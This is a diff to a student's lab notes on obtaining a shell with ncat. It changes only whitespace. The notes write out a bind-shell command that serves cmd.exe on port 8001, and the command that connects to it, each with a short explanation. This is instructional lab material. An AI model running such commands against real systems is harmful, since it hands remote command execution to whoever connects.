@@ -6,10 +6,10 @@ In our lab today, we took the roles of two different individuals to obtain a she
 ## Basic Commands Used
 
 * ncat -l 8001 -e cmd.exe -v 
-* ( started a listener on port 8001, when you connect it will boot cmd.exe. -v is Verbose mode and allows you to see what is happening )
+ ( started a listener on port 8001, when you connect it will boot cmd.exe. -v is Verbose mode and allows you to see what is happening )
 
 * ncat X.X.X.X 8001
-( Connects to the Target IP on Port 8001 )
+ ( Connects to the Target IP on Port 8001 )
 
 
 ### Important Terms
